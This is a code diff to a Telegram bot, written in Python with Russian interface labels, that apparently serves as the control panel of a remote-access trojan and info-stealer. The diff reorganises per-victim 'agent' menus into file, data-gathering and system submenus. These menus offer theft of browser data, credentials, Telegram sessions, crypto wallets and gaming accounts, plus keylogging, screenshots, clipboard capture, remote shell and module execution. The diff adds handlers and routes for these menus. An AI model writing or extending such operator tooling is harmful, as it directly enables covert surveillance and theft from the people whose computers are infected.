@@ -91,20 +91,40 @@ class Bot:
     def agent_kb(self, aid: str) -> InlineKeyboardMarkup:
         return InlineKeyboardMarkup(inline_keyboard=[
             [btn("💻 Shell", f"sh:{aid}"), btn("ℹ️ Инфо", f"info:{aid}")],
+            [btn("📂 Файлы", f"files:{aid}"), btn("🏮 Процессы", f"procs:{aid}")],
+            [btn("📦 Сбор данных", f"gather:{aid}"), btn("🖥 Система", f"sys:{aid}")],
+            [btn("📜 История", f"hist:{aid}"), btn("🧾 События", f"events:{aid}")],
+        ])
+
+    def files_kb(self, aid: str) -> InlineKeyboardMarkup:
+        return InlineKeyboardMarkup(inline_keyboard=[
             [btn("🏠 PWD", f"pwd:{aid}"), btn("📂 LS", f"path:{aid}")],
             [btn("⬇️ Скачать", f"dl:{aid}"), btn("⬆️ Загрузить", f"ul:{aid}")],
-            [btn("🏮 Процессы", f"procs:{aid}"), btn("🔌 Сети", f"netstat:{aid}")],
-            [btn("📸 Скрин", f"shot:{aid}"), btn("📜 История", f"hist:{aid}")],
-            [btn("🖥 Железо", f"hw:{aid}"), btn("📝 Заметка", f"note:{aid}")],
-            [btn("⚙️ kill PID", f"kill:{aid}"), btn("📦 Модули", f"mods:{aid}")],
-            [btn("😴 Сон", f"sleep:{aid}"), btn("🔁 Переустановить", f"install:{aid}")],
-            [btn("⬆️ Обновить", f"update:{aid}"), btn("♻️ Конфиг", f"reload:{aid}")],
-            [btn("▶️ Запустить модуль", f"run:{aid}")],
+            [btn("🔎 Поиск", f"find:{aid}"), btn("📄 Документы", f"docs:{aid}")],
+            [btn("⬅️ Назад", f"pc:{aid}"), btn("📋 Буфер", f"clipget:{aid}")],
+        ])
+
+    def gather_kb(self, aid: str) -> InlineKeyboardMarkup:
+        return InlineKeyboardMarkup(inline_keyboard=[
+            [btn("🗝 Браузеры", f"browsers:{aid}"), btn("🔑 Креды", f"creds:{aid}")],
+            [btn("📨 TG", f"steal:{aid}"), btn("🪙 Кошельки", f"wallets:{aid}")],
+            [btn("🎮 Игры", f"games:{aid}"), btn("🛡 VPN", f"vpn:{aid}")],
+            [btn("📦 Всё", f"harvest:{aid}"), btn("🗃 Добыча", f"loot:{aid}")],
+            [btn("⬅️ Назад", f"pc:{aid}")],
+        ])
+
+    def sys_kb(self, aid: str) -> InlineKeyboardMarkup:
+        return InlineKeyboardMarkup(inline_keyboard=[
             [btn("⌨️ Клавиши", f"keys:{aid}"), btn("🧠 Слова", f"stem:{aid}")],
-            [btn("📨 TG-сессия", f"steal:{aid}"), btn("🗝 Браузеры", f"browsers:{aid}")],
-            [btn("🪙 Кошельки", f"wallets:{aid}"), btn("🎮 Steam/Discord", f"games:{aid}")],
-            [btn("🧭 Профиль", f"profile:{aid}"), btn("🗃 Добыча", f"loot:{aid}")],
-            [btn("🔑 Креды", f"creds:{aid}"), btn("📦 Всё собрать", f"harvest:{aid}")],
+            [btn("🔌 Сети", f"netstat:{aid}"), btn("⚙️ kill PID", f"kill:{aid}")],
+            [btn("📸 Скрин", f"shot:{aid}"), btn("🖥 Железо", f"hw:{aid}")],
+            [btn("📝 Заметка", f"note:{aid}"), btn("🧭 Профиль", f"profile:{aid}")],
+            [btn("😴 Сон", f"sleep:{aid}"), btn("🔌 Питание", f"power:{aid}")],
+            [btn("♻️ Конфиг", f"reload:{aid}"), btn("⬆️ Обновить", f"update:{aid}")],
+            [btn("🔁 Переустановить", f"install:{aid}"), btn("📦 Модули", f"mods:{aid}")],
+            [btn("▶️ Запуск модуля", f"run:{aid}"), btn("💬 Сообщение", f"msgbox:{aid}")],
+            [btn("🌐 Открыть URL", f"open:{aid}"), btn("📋 В буфер", f"clipset:{aid}")],
+            [btn("⬅️ Назад", f"pc:{aid}")],
         ])
 
     # ---------- служебное ----------
@@ -498,6 +518,28 @@ class Bot:
         )
         if cq.message is not None:
             await cq.message.delete()
+
+    async def cb_files(self, cq: CallbackQuery) -> None:
+        await cq.answer()
+        a = await self.agent_or_alert(cq)
+        if a:
+            await self.say(cq, f"📂 <b>Файлы</b> на {html.escape(a['hostname'])}", reply_markup=self.files_kb(a["id"]))
+
+    async def cb_gather(self, cq: CallbackQuery) -> None:
+        await cq.answer()
+        a = await self.agent_or_alert(cq)
+        if a:
+            await self.say(cq, f"📦 <b>Сбор данных</b> с {html.escape(a['hostname'])}", reply_markup=self.gather_kb(a["id"]))
+
+    async def cb_sys(self, cq: CallbackQuery) -> None:
+        await cq.answer()
+        a = await self.agent_or_alert(cq)
+        if a:
+            await self.say(cq, f"🖥 <b>Система</b> {html.escape(a['hostname'])}", reply_markup=self.sys_kb(a["id"]))
+
+    async def cb_clipget(self, cq: CallbackQuery) -> None:
+        await cq.answer()
+        await self.run_task(cq.message, self._cid(cq), "clip", label="📋 буфер")
 
     async def cb_pc(self, cq: CallbackQuery) -> None:
         await cq.answer()
@@ -1024,6 +1066,10 @@ def build_router(bot: Bot) -> Router:
     r.callback_query(F.data.startswith("harvest:"))(bot.cb_harvest)
     r.callback_query(F.data.startswith("loot:"))(bot.cb_loot_pc)
     r.callback_query(F.data.startswith("events:"))(bot.cb_events)
+    r.callback_query(F.data.startswith("files:"))(bot.cb_files)
+    r.callback_query(F.data.startswith("gather:"))(bot.cb_gather)
+    r.callback_query(F.data.startswith("sys:"))(bot.cb_sys)
+    r.callback_query(F.data.startswith("clipget:"))(bot.cb_clipget)
     r.callback_query(F.data == "loot_export")(bot.cb_loot_export)
     r.callback_query(F.data.startswith("note:"))(bot.cb_note)
     r.callback_query(F.data.startswith("kill:"))(bot.cb_kill)
